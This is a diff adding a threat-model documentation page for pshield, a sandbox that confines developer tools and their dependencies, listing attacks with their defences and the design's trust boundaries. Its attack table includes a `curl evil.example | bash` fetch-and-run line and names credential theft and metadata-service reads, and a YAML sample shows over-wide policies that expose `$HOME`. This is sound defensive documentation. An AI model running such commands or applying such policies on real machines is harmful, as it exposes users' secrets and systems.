@@ -1,0 +1,210 @@
+---
+# SPDX-FileCopyrightText: 2026 Zentic Software Inc.
+# SPDX-License-Identifier: LicenseRef-Zentic-Proprietary
+title: "Threat model"
+description: "What pshield defends against, what it explicitly does not, and the trust boundaries it depends on."
+---
+
+pshield constrains code that the user has chosen to run, on the assumption that the code is hostile. This page fixes the
+adversary, the attacks in scope with the defence for each, the attacks out of scope, and the four trust boundaries the
+design rests on. Anything listed under [Out of scope](#out-of-scope) is a design boundary, so a report of it is not a
+defect report.
+
+## Who is the adversary?
+
+The attacker controls code the user runs: a package in the dependency tree, a transitive dependency of it, a build
+plugin, an IDE extension. That code runs with the user's uid, on the user's machine, at a moment the user initiated.
+
+The attacker does not control the host kernel, bubblewrap, the pshield binaries, `/etc/pshield`, or the systemd user
+session. These are the trust anchors. An attacker who can write to any of them is outside the model, because nothing
+would be left to enforce with.
+
+## Which attacks are in scope?
+
+Each row names the attack, the defence, and the component that applies it. The pshield wrapper is the `pshield` command,
+which builds the sandbox from the tool's policy before starting the tool. `pshield-service` is the host process that
+decides every network connection the sandbox makes. `xdg-dbus-proxy` filters the D-Bus socket.
+
+| Attack                                          | Defence                                                                   | Layer                   |
+| ----------------------------------------------- | ------------------------------------------------------------------------- | ----------------------- |
+| Read `~/.ssh`, `~/.aws`, browser cookie jars    | Path was never bind-mounted                                               | bubblewrap mount policy |
+| Exfiltrate secrets from the environment         | Environment starts empty, and only variables the policy allows are passed | pshield wrapper         |
+| `curl evil.example \| bash`                     | Host not among the policy's allowed hosts                                 | pshield-service         |
+| Raw socket to a hardcoded IP                    | No route exists in the network namespace                                  | `--unshare-net`         |
+| Reach a permitted host on another port          | Each allow entry names its ports (`port_not_allowed`)                     | pshield-service         |
+| Reach a database on the host loopback           | Loopback is never dialled, and only ports the policy forwards are relayed | pshield-service         |
+| Read cloud credentials from a metadata service  | Link-local addresses such as `169.254.169.254` are never dialled          | pshield-service         |
+| Send UDP to a host allowed for TCP              | `tcp://` and `udp://` entries are separate, and every datagram is checked | pshield-service         |
+| Call arbitrary desktop services over D-Bus      | `xdg-dbus-proxy --filter` passes only the bus names the policy lists      | xdg-dbus-proxy          |
+| Install a package published minutes ago         | A profile with the date fence adds npm's `--before` date to every install | pshield wrapper         |
+| Widen its own policy for the next run           | A project config applies only once root registers it, and is read-only    | pshield wrapper         |
+| Replace pshield's command shim with a binary    | The shim directory is read-only in every sandbox                          | bubblewrap mount policy |
+| Forge or replay the token that identifies a run | Token file lives outside the sandbox, and a token dies with its run       | pshield-service         |
+| `umount` a bind mount to see underneath         | `MNT_LOCKED` on every bubblewrap mount                                    | kernel                  |
+
+Each row has a test, most of them adversarial integration tests in `tests/integration`. They cover token forgery, a
+missing token, traversal in a token name, `umount`, a write to a read-only mount, `share: [net]` in a tool profile, port
+overlap, per-port and per-protocol rules, forbidden destinations, and tampering with a read-only `.pshield/` directory.
+
+## Out of scope
+
+### Kernel and bubblewrap escape
+
+pshield operates above the kernel trust boundary, so a user-namespace or bubblewrap vulnerability defeats it completely.
+pshield adds no defence here and claims none. The mitigation is a patched kernel and bubblewrap.
+
+### A compromised allowlisted registry
+
+pshield mediates where a tool connects, and has no view of what the far end returns. If `registry.npmjs.org` is allowed
+and serves a malicious tarball, the connection is allowed because the host is allowed.
+
+The mitigations sit elsewhere: lockfiles with integrity hashes, the date fence described in the
+[npm guide](/docs/guides/npm#the-date-fence), and dependency scanning.
+
+### A policy that is too wide
+
+pshield enforces the policy as written. Each of these is legal, and each removes the layer it touches:
+
+```yaml
+environment:
+  allow: ["*"] # forwards the entire host environment
+
+filesystem:
+  rw:
+    - "$HOME" # hands over the home directory, credentials included
+
+subcommand_bypass: # argument patterns that run the tool without a sandbox
+  - "." # matches everything, so nothing is ever sandboxed
+```
+
+The profiles shipped with pshield are written narrowly, and a profile that pulls in others with `include:` only gains
+access. A workspace config can widen a profile as well, which is why it takes effect only once registered. A profile or
+workspace config deserves the review a firewall rule gets.
+
+### Traffic beyond the first hop
+
+pshield checks the connection a tool opens and has no view of what travels inside it. An allowed SSH server reached with
+`ProxyJump`, or used with `ssh -L`, `-D`, or `-R`, can carry traffic on to hosts pshield never sees, and so can any
+allowed host that acts as a proxy. Forwarding limits belong on the servers (`AllowTcpForwarding`, `PermitOpen`). See
+[SSH](/docs/concepts/default-deny#ssh).
+
+### Covert channels and side channels
+
+Timing, cache, and resource-contention channels are not addressed. A sandboxed tool shares CPU and memory with the host
+and can observe both.
+
+### Denial of service
+
+pshield sets no cgroup limits, so a sandboxed tool can exhaust CPU, memory, or disk within its mounts. systemd resource
+controls cover that case.
+
+### Data the tool legitimately holds
+
+A policy that mounts `$PWD` read-write grants the source tree. pshield offers nothing against a dependency that reads
+the source code, because the tool needs that code to do its job. The only defence is not running the dependency.
+
+### Files a tool leaves behind
+
+A read-write mount is a host directory that the policy lets the tool change, such as the project directory. Whatever the
+tool writes there stays on the host after the sandbox is gone. If the host later runs one of those files outside a
+sandbox, that code runs with the user's full access. Examples are a script in the project directory, a git hook in
+`.git/hooks`, a program in a virtualenv's `bin/`, and a package installed into a user directory such as `~/.local`.
+
+pshield confines the tool while it runs. What the tool leaves behind is the user's to review before running it. Narrow
+read-write mounts shrink what a tool can leave, so the profiles shipped with pshield mount the directories that hold
+installed commands read-only, or leave them out, and send global installs to the project's `.pshield-local` folder
+instead (see [Where installs go](/docs/guides/installs)):
+
+| Profiles         | Read-only in the sandbox                                      | Installs into `.pshield-local`                               |
+| ---------------- | ------------------------------------------------------------- | ------------------------------------------------------------ |
+| pip, pip3, uv    | `~/.local/bin`, uv's Pythons and tools in `~/.local/share/uv` | `pip install --user`, `uv tool install`, `uv python install` |
+| npm, npx         | nvm's node versions, `~/.nvm/versions/node/*`                 | `npm install -g`                                             |
+| jetbrains        | nvm's node versions                                           | Nothing, `npm install -g` fails in an IDE's sandbox          |
+| go               | `~/go/bin`                                                    | `go install`                                                 |
+| cargo, rustrover | `~/.cargo` except its caches, and `~/.rustup`                 | `cargo install`                                              |
+| pnpm             | `PNPM_HOME` and its store, nvm's node versions                | `pnpm add -g`                                                |
+| yarn             | `~/.yarn/bin`, `~/.yarn/lib`, nvm's node versions             | `yarn global add`                                            |
+| nvm              | `nvm.sh` and nvm's other scripts                              | Nothing, nvm still installs                                  |
+
+`.pshield-local` is itself something a tool leaves behind. It is never on the host `PATH`, but a sandboxed build can
+change a command there that a later sandboxed run of the project calls, perhaps under a profile with more access, such
+as an IDE's. And a program run from it outside pshield, by path or by an IDE started without pshield, runs unsandboxed.
+
+Some profiles install code that runs on the host, so their install directories stay writable. nvm writes node versions
+and their global packages under `~/.nvm/versions`. conda writes environments, including the base environment that
+`conda init` puts on the host `PATH`. pip, pip3, and uv install into the active conda environment or pyenv version, so
+they can write conda's installs and `~/.pyenv` too. Code installed through them runs on the host as it would without
+pshield, and a package that pip installs anywhere, even into a project's virtualenv, can change the base environment.
+Projects that do not use conda or pyenv are unaffected.
+
+## Which trust boundaries carry the design?
+
+Four boundaries carry the design. A misconfiguration that crosses one is more serious than a too-wide allow list,
+because it breaks the mechanism that enforces every allow list.
+
+### 1. The token directory is never mounted
+
+`$XDG_RUNTIME_DIR/pshield/tokens/` holds the proxy token, the resolved network allow list, and the port-forwarding
+registration files. No sandbox mounts it.
+
+Port forwarding depends on this. `pshield-service` listens on a forwarding socket only when a registration file exists,
+and only the `pshield` command, running outside the sandbox, can create one. A sandboxed tool cannot register a port for
+itself, because the directory where registrations live is absent from its mount namespace.
+
+### 2. The bridge owns the token header
+
+`pshield-bridge` is the relay inside the sandbox that carries every connection out to `pshield-service`. It adds the
+run's token as an `X-Pshield-Token` header to every CONNECT it forwards and overwrites any value the sandboxed tool
+sets. The test suite verifies the overwrite end to end. For a plain-HTTP request the bridge strips all of pshield's
+headers before sending, so the token never reaches the origin. A valid token resolves only to the policy of the run it
+was minted for, so stealing a token between tools gains no access.
+
+A token is valid only while the `pshield` process that started its run is alive. If that process dies without cleaning
+up, for example after a `SIGKILL`, `pshield-service` revokes the token within half a second, kills the sandbox's
+processes, and logs a `REVOKED` record. A token name containing a path separator or a dot is refused, so a forged name
+cannot point outside the token directory.
+
+The token also never appears on a command line or in the path of any mount, because any process that can see another's
+PID can read its `/proc/<pid>/cmdline` and `/proc/<pid>/mountinfo`. The bridge reads the token from an inherited pipe,
+and every per-run directory is named by a run ID, a short identifier derived one way from the token that also appears in
+the logs.
+
+### 3. Workspace configuration is anchored outside the sandbox
+
+A sandboxed tool usually has write access to `$PWD`. If pshield honoured any `.pshield/config.yaml` found there, a tool
+could widen its own network allow list and have the change take effect on the next run, a drop-and-wait privilege
+escalation.
+
+Registration closes that path. A workspace takes effect only once `sudo pshield workspace add` lists it in root-owned
+`/etc/pshield/config.yaml`, and an unregistered file is ignored. During a run, `<root>/.pshield/` is mounted read-only
+in the sandbox, so the tool cannot alter the config that governs it. Registration is the primary defence, and the
+read-only mount is defence in depth. [Workspaces](/docs/concepts/workspaces) gives the full model.
+
+### 4. Shim symlinks are read-only in every sandbox
+
+Some tools are shell functions that find their binary through an environment variable. For these, pshield points the
+variable at a shim, a symlink in `~/.local/share/pshield/bin` that runs the tool through pshield (the `exe_var` install
+method). A tool with write access to an enclosing path, such as a profile that mounts `~/.local` read-write, could
+replace a shim with its own binary and be executed as that tool on the next invocation. The shim directory is mounted
+read-only in every sandbox, so no sandbox can rewrite the symlink.
+
+## How are flaws reported?
+
+A flaw in the enforcement path is a way to reach a host, path, or variable the policy does not grant, or to change the
+policy from inside a sandbox. Report it privately, not in a public issue: through
+[GitHub's private vulnerability reporting](https://github.com/zentic-software/pshield/security/advisories/new), or by
+email to <Email kind="security" />. Include the output of `pshield version`, the profile, the workspace config if one
+applies, the command, and the relevant journal lines.
+
+A report is acknowledged within 3 business days. The fix ships in a new release, and the issue is disclosed in
+coordination with the reporter within 90 days of the report. Only the latest release receives security fixes. The full
+policy is `SECURITY.md` in the repository.
+
+A shipped tool profile that is wider than its tool needs is worth reporting too. That is a judgement call rather than a
+flaw in the enforcement, so a public issue suits it.
+
+## Where to go next
+
+- [Workspaces](/docs/concepts/workspaces): the registration model behind the third trust boundary.
+- [Default-deny](/docs/concepts/default-deny): the kernel primitive behind each in-scope defence.
+- [Log format](/docs/reference/logging): the records to attach to a report.
